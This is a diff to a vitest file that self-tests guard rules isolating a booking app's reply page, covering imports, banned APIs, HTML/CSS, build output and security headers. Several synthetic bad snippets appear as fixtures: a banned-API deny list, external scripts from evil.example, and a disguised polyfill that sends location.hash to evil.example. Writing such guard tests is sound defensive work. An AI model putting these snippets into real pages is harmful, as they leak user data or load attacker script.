@@ -1,6 +1,7 @@
 // Guard self-tests: every rule in tests/guards/lib.mjs must FAIL on a deliberately bad snippet and PASS on a good one.
 // If a guard silently stops working, this file goes red. Synthetic snippets only.
 import { spawnSync } from "node:child_process";
+import { createHash } from "node:crypto";
 import { rmSync, writeFileSync } from "node:fs";
 import { fileURLToPath } from "node:url";
 import { describe, expect, it } from "vitest";
@@ -877,5 +878,215 @@ describe("F-G3: auth-isolation", () => {
   it("ignores type-only imports and unrelated modules (a look-alike name is not auth)", () => {
     expect(G.scanAuthIsolation("import type { T } from '../auth/copy';", "src/pages/home.ts")).toEqual([]);
     expect(G.scanAuthIsolation("import { a } from '../lib/authority'; import { b } from '../content/supabase-config-x';", "src/pages/home.ts")).toEqual([]);
+  });
+});
+
+describe("D-010 reply closure: imports (R1-12)", () => {
+  const f = "src/reply/main.ts";
+  it("allows imports inside src/reply/ (type-only too)", () => {
+    expect(G.scanReplyImports("import { A } from './copy'; import type { B } from './parse'; export * from './config.ts';", f)).toEqual([]);
+  });
+  it.each([
+    ["a proposable lib", "import { x } from '../lib/pricing';"],
+    ["a component", "import { x } from '../components/dom';"],
+    ["a type-only import outside", "import type { T } from '../lib/contracts';"],
+    ["an npm package", "import { z } from 'zod';"],
+    ["a node module", "import fs from 'node:fs';"],
+    ["a re-export outside", "export { a } from '../content/copy';"],
+    ["a dynamic import", "const m = () => import('./copy');"],
+    ["a path that climbs out and back", "import { x } from '../reply/../lib/a';"],
+    ["a look-alike folder", "import { x } from '../reply-notes/a';"],
+  ])("refuses %s", (_n, src) => {
+    expect(count(G.scanReplyImports(src, f))).toBeGreaterThan(0);
+  });
+});
+
+describe("D-010 reply closure: who may import link.ts", () => {
+  const imp = "import { buildReplyLink } from '../reply/link';";
+  it("allows the two named files", () => {
+    expect(G.scanReplyLinkImporters(imp, "src/components/booking-state.ts")).toEqual([]);
+    expect(G.scanReplyLinkImporters("import { buildReplyLink } from '../reply/link.ts';", "src/lib/booking-schema.ts")).toEqual([]);
+  });
+  it("refuses any other file, including a dynamic import and a re-export", () => {
+    expect(G.scanReplyLinkImporters(imp, "src/pages/book.ts")).toHaveLength(1);
+    expect(G.scanReplyLinkImporters("import('../reply/link')", "src/pages/home.ts")).toHaveLength(1);
+    expect(G.scanReplyLinkImporters("export * from './reply/link';", "src/main.ts")).toHaveLength(1);
+    expect(G.scanReplyLinkImporters(imp.replace("../reply", "../../reply"), "src/components/deep/x.ts")).toHaveLength(1);
+  });
+  it("lets type-only imports and other reply modules through", () => {
+    expect(G.scanReplyLinkImporters("import type { ReplyAction } from '../reply/link';", "src/pages/book.ts")).toEqual([]);
+    expect(G.scanReplyLinkImporters("import { REPLY_PATH } from '../reply/config';", "src/pages/book.ts")).toEqual([]);
+  });
+});
+
+describe("D-010 reply closure: banned APIs (R1-12)", () => {
+  const bad = (src: string) => G.scanReplyBannedApis(src, "src/reply/main.ts");
+  it.each([
+    ["fetch", "fetch('/x');"],
+    ["window.fetch", "window.fetch('/x');"],
+    ["XMLHttpRequest", "new XMLHttpRequest();"],
+    ["sendBeacon", "navigator.sendBeacon('/x', 'y');"],
+    ["WebSocket", "new WebSocket('wss://x');"],
+    ["localStorage", "localStorage.setItem('a', 'b');"],
+    ["sessionStorage", "sessionStorage.getItem('a');"],
+    ["indexedDB", "indexedDB.open('a');"],
+    ["setTimeout", "setTimeout(() => 1, 5);"],
+    ["setInterval", "setInterval(() => 1, 5);"],
+    ["innerHTML", "document.body.innerHTML = '<b>x</b>';"],
+    ["outerHTML", "el.outerHTML = 'x';"],
+    ["insertAdjacentHTML", "el.insertAdjacentHTML('beforeend', 'x');"],
+    ["document.write", "document.write('x');"],
+    ["document.cookie", "const c = document.cookie;"],
+    ["caches", "caches.open('a');"],
+    ["BroadcastChannel", "new BroadcastChannel('a');"],
+    ["postMessage", "window.postMessage('a', '*');"],
+    ["eval", "eval('1');"],
+    ["new Function", "new Function('return 1');"],
+    ["window.open", "window.open('mailto:a@b.co');"],
+    ["location.assign", "location.assign('/x');"],
+    ["location.replace", "location.replace('/x');"],
+    ["location.href =", "location.href = 'mailto:a@b.co';"],
+    ["window.location =", "window.location = 'x';"],
+    ["dynamic import", "import('./a');"],
+    ["string-keyed access", "window['fetch']('/x');"],
+    ["computed access on window", "window[name]('/x');"],
+    ["globalThis", "globalThis.f;"],
+    ["service worker", "navigator.serviceWorker.register('/sw.js');"],
+  ])("flags %s", (_n, src) => {
+    expect(count(bad(src))).toBeGreaterThan(0);
+  });
+  it("accepts what the reply page really does", () => {
+    const ok = [
+      "// fetch, setTimeout and innerHTML in a comment are fine",
+      "const hash = location.hash;",
+      "history.replaceState(null, '', '/reply');",
+      "const p = document.createElement('p'); p.textContent = 'we never fetch anything or use localStorage';",
+      "const o = { fetch: 1, setTimeout: 2 }; export const k = o;",
+      "const t = TEMPLATES[key]; const first = parts[0];",
+      "anchor.setAttribute('href', draft.href);",
+    ].join("\n");
+    expect(bad(ok)).toEqual([]);
+  });
+});
+
+describe("D-010 reply.html and reply.css", () => {
+  const page = (body: string) => `<!doctype html><html><head><link rel="stylesheet" href="/src/reply/reply.css" /></head><body><main id="reply">${body}</main><script type="module" src="/src/reply/main.ts"></script></body></html>`;
+  it("accepts the real shape", () => {
+    expect(G.scanReplyHtml(page("<noscript><p>No JS</p></noscript>"))).toEqual([]);
+  });
+  it.each([
+    ["an inline script", page("<script>alert(1)</script>")],
+    ["a script from another folder", page("").replace("/src/reply/main.ts", "/src/main.ts")],
+    ["an external script", page("").replace("/src/reply/main.ts", "https://evil.example/a.js")],
+    ["a stylesheet from the app", page("").replace("/src/reply/reply.css", "/src/styles/tokens.css")],
+    ["a link", page('<a href="/console">Console</a>')],
+    ["a form", page('<form action="/x"></form>')],
+    ["an image", page('<img src="/x.png">')],
+    ["an iframe", page('<iframe src="/console"></iframe>')],
+    ["a base tag", page('<base href="https://evil.example/">')],
+    ["a style attribute", page('<p style="color:red">x</p>')],
+    ["a meta refresh", page('<meta http-equiv="refresh" content="0;url=/x">')],
+  ])("refuses %s", (_n, html) => {
+    expect(count(G.scanReplyHtml(html))).toBeGreaterThan(0);
+  });
+  it("css: refuses @import and url()", () => {
+    expect(G.scanReplyCss(".a{color:red}/* url(x) @import */")).toEqual([]);
+    expect(count(G.scanReplyCss("@import 'x.css';"))).toBe(1);
+    expect(count(G.scanReplyCss(".a{background:url(https://evil.example/x.png)}"))).toBe(1);
+  });
+});
+
+describe("D-010 reply dist closure (shared config chunk accepted, anything else refused)", () => {
+  const polyfill = '(function(){const o=document.createElement("link").relList;if(o&&o.supports&&o.supports("modulepreload"))return;const s=e=>{fetch(e.href,{})};for(const e of document.querySelectorAll(\'link[rel="modulepreload"]\'))s(e)})();';
+  const cfg = `${polyfill}const i="https://photobooking-beltram.netlify.app",c="/reply";export{i as M,c as b};`;
+  const META = `<meta http-equiv="Content-Security-Policy" content="${G.REPLY_CSP.replace("; frame-ancestors 'none'", "")}">`;
+  const sha = createHash("sha256").update(polyfill).digest("hex");
+  const html = META + '<script type="module" crossorigin src="/assets/reply-AAA.js"></script><link rel="modulepreload" crossorigin href="/assets/config-BBB.js"><link rel="stylesheet" crossorigin href="/assets/reply-CCC.css">';
+  const build = (over: Record<string, string> = {}, drop: string[] = []) =>
+    Object.entries({
+      "reply.html": html,
+      "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";document.getElementById("reply").textContent=a;',
+      "assets/config-BBB.js": cfg,
+      "assets/reply-CCC.css": ".reply{color:#111}",
+      "index.html": '<script type="module" src="/assets/index-ZZZ.js"></script>',
+      "assets/index-ZZZ.js": 'import{M as a}from"./config-BBB.js";fetch("/api/forecast");',
+      ...over,
+    }).filter(([p]) => !drop.includes(p)).map(([path, text]) => ({ path, bytes: Buffer.from(text) }));
+  const run = (over?: Record<string, string>, drop?: string[], foreignLiterals: string[] = []) =>
+    G.distReplyRule(build(over, drop), { polyfillSha256: sha, foreignLiterals }).violations.map((v) => v.message);
+
+  it("passes the real shape: its own chunk plus the shared constants chunk with Vite's polyfill", () => {
+    expect(run()).toEqual([]);
+  });
+  it("does not look at index.html's own chunk (it may use fetch)", () => {
+    expect(run({ "assets/index-ZZZ.js": 'fetch("/api/console/x");' })).toEqual([]);
+  });
+  it.each([
+    ["fetch in the entry", { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";fetch("/x");' }],
+    ["fetch in the shared chunk beyond the polyfill", { "assets/config-BBB.js": `${cfg}fetch("/x");` }],
+    ["a timer", { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";setTimeout(()=>1,5);' }],
+    ["localStorage", { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";localStorage.a=1;' }],
+    ["innerHTML", { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";x.innerHTML=a;' }],
+    ["a dynamic import", { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";import("./x.js");' }],
+    ["booking code in the shared chunk", { "assets/config-BBB.js": `${cfg}const f="form-name";` }],
+    ["a Payment Link", { "assets/config-BBB.js": `${cfg}const p="https://buy.stripe.com/abc";` }],
+    ["an API path", { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";const u="/api/console/jobs";' }],
+    ["a CSS url()", { "assets/reply-CCC.css": ".a{background:url(/x.png)}" }],
+  ])("refuses %s", (_n, over) => {
+    expect(run(over).length).toBeGreaterThan(0);
+  });
+  it("refuses a shared chunk that is not named for a reply module", () => {
+    const chunk = { "reply.html": html.replace("config-BBB", "pages-BBB"), "assets/pages-BBB.js": cfg, "assets/reply-AAA.js": 'import{M as a}from"./pages-BBB.js";a;' };
+    expect(run(chunk, ["assets/config-BBB.js"]).some((m) => m.includes("not named for a reply module"))).toBe(true);
+  });
+  it("refuses a closure that grew past the size limit", () => {
+    expect(run({ "assets/config-BBB.js": `${cfg}const pad="${"x".repeat(G.REPLY_DIST_MAX_BYTES)}";` }).some((m) => m.includes("limit"))).toBe(true);
+  });
+  it("refuses an external or off-assets reference and a missing file", () => {
+    expect(run({ "reply.html": html.replace("/assets/reply-AAA.js", "https://evil.example/a.js") }).length).toBeGreaterThan(0);
+    expect(run({ "reply.html": html.replace("/assets/reply-AAA.js", "/assets/../index.js") }).length).toBeGreaterThan(0);
+    expect(run({}, ["assets/config-BBB.js"]).some((m) => m.includes("missing"))).toBe(true);
+    expect(run({ "reply.html": html + "<script>1</script>" }).length).toBeGreaterThan(0);
+  });
+  it("C-1: a polyfill-shaped block that is not Vite's pinned one gets no fetch exemption", () => {
+    const sneaky = cfg.replace("fetch(e.href,{})", 'fetch("//evil.example/"+location.hash)');
+    expect(run({ "assets/config-BBB.js": sneaky }).some((m) => m.includes("not Vite's pinned one"))).toBe(true);
+    expect(G.distReplyRule(build(), { polyfillSha256: "0".repeat(64) }).violations.length).toBeGreaterThan(0);
+    expect(G.VITE_POLYFILL_SHA256).toMatch(/^[0-9a-f]{64}$/);
+  });
+  it("C-1: a literal from source outside src/reply/ in a reply chunk is refused", () => {
+    const withCode = { "assets/reply-AAA.js": 'import{M as a}from"./config-BBB.js";const t="Please agree to the deposit terms.";' };
+    expect(run(withCode, [], [])).toEqual([]);
+    expect(run(withCode, [], ["Please agree to the deposit terms."]).some((m) => m.includes("outside src/reply"))).toBe(true);
+  });
+  it("reply.html: inline style, and a missing or loosened meta CSP, are refused", () => {
+    expect(run({ "reply.html": html + '<p style="x:y">a</p>' }).length).toBeGreaterThan(0);
+    expect(run({ "reply.html": html.replace(META, "") }).some((m) => m.includes("backstop"))).toBe(true);
+    expect(run({ "reply.html": html.replace("connect-src 'none'", "connect-src *") }).length).toBeGreaterThan(0);
+  });
+  it("fails when reply.html is missing", () => {
+    expect(run({}, ["reply.html"])).toHaveLength(1);
+  });
+});
+
+describe("D-010 N-2: every reply header in both /reply blocks", () => {
+  const block = (path: string, drop: string[] = [], over: Record<string, string> = {}) =>
+    `[[headers]]\n  for = "${path}"\n  [headers.values]\n` +
+    Object.entries({ ...G.REPLY_HEADERS, ...over }).filter(([k]) => !drop.includes(k)).map(([k, v]) => `    ${k} = "${v}"`).join("\n") + "\n";
+  const toml = (a = block("/reply"), b = block("/reply.html")) => `${a}\n${b}`;
+  it("passes when both blocks carry all five", () => {
+    expect(G.replyCspMissing(toml())).toEqual([]);
+  });
+  it.each(Object.keys(G.REPLY_HEADERS))("fails when %s is deleted from /reply, or from /reply.html", (h) => {
+    expect(count(G.replyCspMissing(toml(block("/reply", [h]))))).toBe(1);
+    expect(count(G.replyCspMissing(toml(undefined, block("/reply.html", [h]))))).toBe(1);
+  });
+  it("fails on a wrong value", () => {
+    expect(count(G.replyCspMissing(toml(block("/reply", [], { "Cache-Control": "max-age=60" }))))).toBe(1);
+    expect(count(G.replyCspMissing(toml(block("/reply", [], { "Content-Security-Policy": "default-src 'self'" }))))).toBe(1);
+    expect(count(G.replyCspMissing(toml(undefined, block("/reply.html", [], { "Referrer-Policy": "origin" }))))).toBe(1);
+  });
+  it("fails when a block is missing, and the real netlify.toml passes", () => {
+    expect(count(G.replyCspMissing(block("/reply")))).toBe(1);
   });
 });
